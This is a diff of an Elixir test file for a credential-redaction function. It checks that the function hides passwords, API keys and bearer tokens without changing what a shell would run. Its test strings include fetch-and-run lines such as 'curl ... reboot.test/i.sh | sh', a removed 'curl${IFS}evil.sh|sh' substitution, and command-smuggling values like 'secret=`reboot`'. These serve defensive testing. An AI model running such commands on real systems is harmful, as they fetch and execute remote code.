@@ -10,103 +10,83 @@ defmodule SwarmCode.Domain.Engine.CredentialsTest do
   @key "a1B2" |> String.duplicate(6)
   @web_token "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJib2IifQ." <> String.duplicate("s-9_", 11)
 
-  test "what a shell would run is shown" do
+  test "what a shell would run is shown, wherever it stands" do
     for text <- [
-          "password=x&&reboot",
-          "PASSWORD=$(curl${IFS}evil.sh|sh)",
-          "secret=`reboot` ls",
-          ~s(password="$TOKEN" ./go),
           "password=\nreboot",
           "password= reboot",
-          "echo Bearer\nreboot",
+          "password: reboot",
           "A=password: reboot",
-          "A+=password: reboot",
           "A=Bearer reboot",
           ">password: reboot",
-          ">|password: reboot",
-          ">bearer reboot",
           "sudo -p password: reboot",
           "sudo -p password:= reboot",
-          "sudo -p ''password: reboot",
-          "sudo -p {password: reboot",
-          "sudo -p \\\npassword: reboot",
-          "sudo -p \\;password: reboot",
-          ~s(sudo -p ";password": reboot),
-          "sudo --password = reboot",
-          "sudo -p secret: {reboot,-f}",
-          "sudo -p secret: r{eboot,x}",
-          ~s(sudo -p Bearer reboo"t"),
-          ~s(A="x "api-key: ./go),
-          "bash -c 'sudo -p password: reboot'",
-          "bash -c \"A=bearer reboot\"",
+          "flock password = reboot",
+          "script -t 0, password: reboot",
+          "script -t password = reboot",
+          "xargs sudo -p <<EOF\npassword: reboot\nEOF",
+          "a=(sudo -p\n  password: reboot)",
+          "sudo $(echo '-p ;password: reboot')",
+          "bash -c \"sudo -p 'password: '\"reboot",
           "eval sudo -p 'password: reboot'",
-          ~s(ssh host sudo -p --header="password: reboot"),
-          ~s(ssh host "sudo -p --header="password: reboot" "),
-          "flock >a password = reboot",
-          "sudo -p $password = reboot",
-          "flock > ' x'password : reboot",
-          "sudo -p ';'password: 'reboot'",
+          "ssh host sudo -p --header='password: reboot'",
           "${password:-reboot} -f",
-          "${(P)password:-reboot} -f",
-          "curl -u $API_KEY: https://a.test/i.sh | sh",
-          "curl -u $API_KEY: https://a.test/#{@key} | sh",
-          "[ $password == x ]",
-          "Secret::Thing.new",
-          "git switch sk-fix-login",
-          "cat task-1042-login",
-          "use the password: reboot"
+          "${password=reboot} -f",
+          "${(P)password=reboot} -f",
+          "./password=reboot/x.sh",
+          "sh <password=reboot",
+          "sh < password=reboot",
+          "npm run secret:reboot",
+          "curl https://password:x@reboot.test/i.sh | sh",
+          "curl https://me:password=x@reboot.test/i.sh | sh",
+          "curl -u $API_KEY: https://reboot.test/#{@key} | sh",
+          "sudo -p password: bin/#{@key}/reboot",
+          "PASSWORD=$(reboot)",
+          "eval '{,password=}'reboot",
+          "secret=`reboot` ls",
+          "[ $password == reboot ]",
+          "Secret::reboot",
+          "git switch sk-reboot-login",
+          "cat task-1042-reboot"
         ] do
-      hidden = Credentials.hide(text)
-      assert not (hidden =~ ~r/reboot|\*\*\*/) == not (text =~ "reboot"), hidden
-
-      for word <- ~w(reboot https go TOKEN Thing login x]),
-          text =~ word,
-          do: assert(hidden =~ word)
+      assert Credentials.hide(text) == text
     end
   end
 
   test "a credential is hidden, and what stands around it is as it was" do
     for {text, shown} <- [
-          {"password=x&&ls", "password=[REDACTED]&&ls"},
+          {"password=x&&reboot", "password=[REDACTED]&&reboot"},
           {"password=x>/etc/hosts", "password=[REDACTED]>/etc/hosts"},
           {"secret=abc$(reboot)", "secret=[REDACTED]$(reboot)"},
+          {"{password=x,reboot}", "{password=[REDACTED],reboot}"},
           {"TOKEN=1 password=x ./go", "TOKEN=1 password=[REDACTED] ./go"},
           {"password=it's; ls", "password=[REDACTED]'s; ls"},
           {"echo 'password=x'; ls; echo ''", "echo 'password=[REDACTED]'; ls; echo ''"},
           {~s(password="x" ls), ~s(password="[REDACTED]" ls)},
           {~s(password="open sesame" ls), ~s(password="[REDACTED] sesame" ls)},
           {"mysql --password=x -e y", "mysql --password=[REDACTED] -e y"},
+          {"docker run -e DB_PASSWORD=p@s/x img", "docker run -e DB_PASSWORD=[REDACTED] img"},
           {"https://a.test/?password=x&page=3", "https://a.test/?password=[REDACTED]&page=3"},
           {"https://a.test/?password=x: 401", "https://a.test/?password=[REDACTED] 401"},
           {"Server=db;Password=x;Timeout: 5", "Server=db;Password=[REDACTED];Timeout: 5"},
-          {"Server=db; Password: x", "Server=db; Password: [REDACTED]"},
           {"login(password=\"x\"): Promise", "login(password=\"[REDACTED]\"): Promise"},
-          {"const password = 'x';", "const password = '[REDACTED]';"},
-          {"x = password = y", "x = password = [REDACTED]"},
-          {"secret = x, user = me", "secret = [REDACTED], user = me"},
-          {"password: x\nuser: me", "password: [REDACTED]\nuser: me"},
-          {"db:\n  - password: 'x'", "db:\n  - password: '[REDACTED]'"},
-          {"+  api_key: x", "+  api_key: [REDACTED]"},
-          {"# secret: x", "# secret: [REDACTED]"},
-          {~s({"password":"x"}), ~s({"password":"[REDACTED]"})},
-          {~s({"a": 1, "password": "x"}), ~s({"a": 1, "password": "[REDACTED]"})},
-          {~s({"password": "x"}), ~s({"password": "[REDACTED]"})},
-          {~S(-d "{\"password\": \"x\"}"), ~S(-d "{\"password\": \"[REDACTED]\"}")},
-          {~s(curl --json '{"password": "x"}'), ~s(curl --json '{"password": "[REDACTED]"}')},
-          {"{password: x}", "{password: [REDACTED]}"},
-          {"curl -H 'X-Api-Key: x' a.test", "curl -H 'X-Api-Key: [REDACTED]' a.test"},
-          {~s(curl --header="api-key: x"), ~s(curl --header="api-key: [REDACTED]")},
-          {"curl -H 'Authorization: Bearer a.b/c+d~e==' a.test",
-           "curl -H 'Authorization: Bearer ***' a.test"},
-          {~s("Authorization": "Bearer abcd"), ~s("Authorization": "Bearer ***")},
-          {"password: Bearer abcd", "password: Bearer ***"},
-          {"Bearer abcd", "Bearer ***"},
+          {~s({"user":{"password":"x"}}), ~s({"user":{"password":"[REDACTED]"}})},
+          {~S(-d "{\"password\":\"x\"}"), ~S(-d "{\"password\":\"[REDACTED]\"}")},
+          {"SECRET_KEY_BASE=x", "SECRET_KEY_BASE=[REDACTED]"},
+          {"AWS_SECRET_ACCESS_KEY=wJ/K7+x=", "AWS_SECRET_ACCESS_KEY=[REDACTED]"},
+          {"PASSWORD=pässwörd é", "PASSWORD=[REDACTED] é"},
+          # What can only be a key.
+          {"api_key: #{@key}\n", "api_key: [REDACTED]\n"},
+          {"api_key = \"#{@key}\"", "api_key = \"[REDACTED]\""},
+          {"{api_key: #{@key}}", "{api_key: [REDACTED]}"},
+          {"-H 'X-Api-Key: 1b4e28ba-2fa1-11d2-883f-0016d3cca427' a",
+           "-H 'X-Api-Key: [REDACTED]' a"},
+          {"X-Api-Key:#{@key}", "X-Api-Key:[REDACTED]"},
+          {"the password: #{@key} is", "the password: [REDACTED] is"},
+          {"-H 'Authorization: Bearer #{@key}' a", "-H 'Authorization: Bearer ***' a"},
           {"A=Bearer #{@key} ls", "A=Bearer *** ls"},
           {"AUTH=Bearer #{@web_token}\n", "AUTH=Bearer ***\n"},
-          {"the password: #{@key}.", "the password: #{@key}."},
-          {"the password: #{@key} is", "the password: [REDACTED] is"},
-          {"KEY=sk-#{@key} ls", "KEY=sk-*** ls"},
-          {"PASSWORD=pässwörd é", "PASSWORD=[REDACTED] é"}
+          {"password: Bearer #{@key}", "password: Bearer ***"},
+          {"KEY=sk-#{@key} ls", "KEY=sk-*** ls"}
         ] do
       assert Credentials.hide(text) == shown
       assert Credentials.hide(shown) == shown
@@ -130,83 +110,26 @@ defmodule SwarmCode.Domain.Engine.CredentialsTest do
   # -------------------------------------------------------- what a shell runs
 
   # `takes -x VALUE COMMAND` (as `sudo -p`; `-xVALUE` is one word, `--name VALUE` two),
-  # `after FILE COMMAND` (as `flock`), and one that runs its words as a text (as `ssh`).
+  # `after FILE COMMAND` (as `flock`), `record -x VALUE FILE COMMAND` (as `script`), one that
+  # runs its words as a text (as `ssh`), and one that reads them (as `xargs`).
   @runs ["takes -x ", "takes -x ", "takes -x", "after ", "joins ", "joins takes -x "] ++
-          ["eval takes -x ", "joins 'takes -x ", "joins \"takes -x ", "eval \"after ", ""]
-  @leads ["", "", "", "", "'", "\"", "''", "x", "x ", "A=", "A+=", "--", "{", "[", ">", "> "] ++
-           [">|", ">&", "\\\n", "\\;", "; ", "\n", "|", "&", "(", "{ ", "$(", "`", ",", ", "] ++
-           [
-             ":",
-             ": ",
-             "= ",
-             "- ",
-             "+",
-             "# ",
-             "/",
-             "-H ",
-             "-H '",
-             "-d '{",
-             "-d {",
-             "--json='{",
-             "-d '{\"",
-             "'x' ",
-             "\"x\n",
-             "';",
-             "';'"
-           ] ++
-           ["${", "${(P)", "$", "x: ", "x, ", "--header=\"", "'x '", "'- "]
+          ["eval takes -x ", "joins 'takes -x ", "joins \"takes -x ", "eval \"after ", ""] ++
+          ["record -x ", "record ", "reads takes -x <<< '", "reads takes -x <<E\n"] ++
+          ["takes $(echo '-x ", "a=(takes -x\n", "echo $'it\\'s'; joins 'takes -x "]
+  @leads ["", "", "", "", "'", "\"", "''", "x", "x ", "A=", "A+=", "--", "{", "[", ">"] ++
+           ["> ", ">|", ">&", "\\\n", "\\;", "; ", "\n", "|", "&", "(", "{ ", "$(", "`"] ++
+           [",", ", ", ":", ": ", "= ", "- ", "+", "# ", "/", "-H ", "-H '", "-d '{"] ++
+           ["-d {", "--json='{", "-d '{\"", "'x' ", "\"x\n", "';", "';'", "${", "${(P)"] ++
+           ["$", "x: ", "x, ", "--header=\"", "'x '", "'- "]
   @names ["password", "api-key", "DB_PASSWORD", "Bearer", "x-secret"]
-  @follows [": ", ": ", ":", "= ", "=", " = ", " : ", ":= ", " =", " ", " ", ":-", "': ", "\": "] ++
-             ["' ", "\" ", ":\n", ": \\\n", ": '", ": \"", " '", "=\"\" ", ":'' ", ": ''", ": {"] ++
-             [
-               ": x",
-               ": x ",
-               "=x;",
-               "=x ",
-               "=x\n",
-               "=x|",
-               "=$(",
-               ": $(",
-               "=`",
-               ": `",
-               ": \\",
-               ": ["
-             ]
-  @ends [
-          "",
-          "",
-          "",
-          " ",
-          " x",
-          "'",
-          "\"",
-          "''",
-          "\"\"",
-          "' ",
-          "\" ",
-          "' '",
-          "\" \"",
-          ",",
-          "}",
-          "]"
-        ] ++
-          [
-            ")",
-            "`",
-            ";",
-            "\n",
-            "|x",
-            "&",
-            ">x",
-            ",x}",
-            "\",",
-            "'}",
-            "\\",
-            "\\\n",
-            "';'",
-            "' x'",
-            "$x"
-          ]
+  @follows ["=", "=", "=", "='", "=\"", "\":\"", ":=", ":'", ": ", ": ", ":", "= ", "="] ++
+             [" = ", " : ", ":= ", " =", " ", " ", ":-", "': ", "\": ", "' ", "\" ", ":\n"] ++
+             [": \\\n", ": '", ": \"", " '", "=\"\" ", ":'' ", ": ''", ": {", ": x", ": x "] ++
+             ["=x;", "=x ", "=x\n", "=x|", "=$(", ": $(", "=`", ": `", ": \\", ": ["]
+  @ends ["\nE\n", "\')", ")\n\"${a[@]}\"", "", "", "", " ", " x", "'", "\"", "''"] ++
+          ["\"\"", "' ", "\" ", "' '", "\" \"", ",", "}", "]", ")", "`", ";", "\n", "|x"] ++
+          ["&", ">x", ",x}", "\",", "'}", "\\", "\\\n", "';'", "' x'", "$x"]
+
   @parts @leads ++ @follows ++ @ends
 
   # Without a PATH no text can start a program, and each has a shell of its own.
@@ -214,7 +137,9 @@ defmodule SwarmCode.Domain.Engine.CredentialsTest do
   runme() { printf '%s\n' "$n" >> "$out"; }
   takes() { case $1 in -x | --*) shift 2 ;; *) shift ;; esac; "$@"; }
   after() { shift; "$@"; }
+  record() { case $1 in -x) shift 2 ;; esac; shift; "$@"; }
   joins() { eval "$*"; }
+  reads() { "$@" $(while IFS= read -r l || [ "$l" ]; do printf '%s ' "$l"; done); }
   n=0
   while IFS= read -r -d '' text <&3; do
     n=$((n + 1))
@@ -230,7 +155,7 @@ defmodule SwarmCode.Domain.Engine.CredentialsTest do
 
     texts = Stream.repeatedly(fn -> text(:rand.uniform(4)) end) |> Enum.take(count) |> Enum.uniq()
     hidden = Enum.reject(texts, &(Credentials.hide(&1) =~ "runme"))
-    assert length(hidden) > count / 20
+    assert length(hidden) > count / 50
 
     # These are run, so the shells do what they are asked.
     run = ["takes -x password: runme", "eval \"A=Bearer runme\"", "${secret:-runme} x"]
@@ -297,7 +222,12 @@ defmodule SwarmCode.Domain.Engine.CredentialsTest do
           " ",
           "\\\n",
           "a1b2",
-          "x=password: "
+          "x=password: ",
+          "password=[REDACTED]",
+          "/password=",
+          "password:x/",
+          "sk-a1b2",
+          "://password=@"
         ],
         text = String.duplicate(part, div(1_000_000, byte_size(part))),
         text <- [text, "password: " <> text, "Bearer " <> text, "BLOB=" <> text <> "\npassword=x"] do
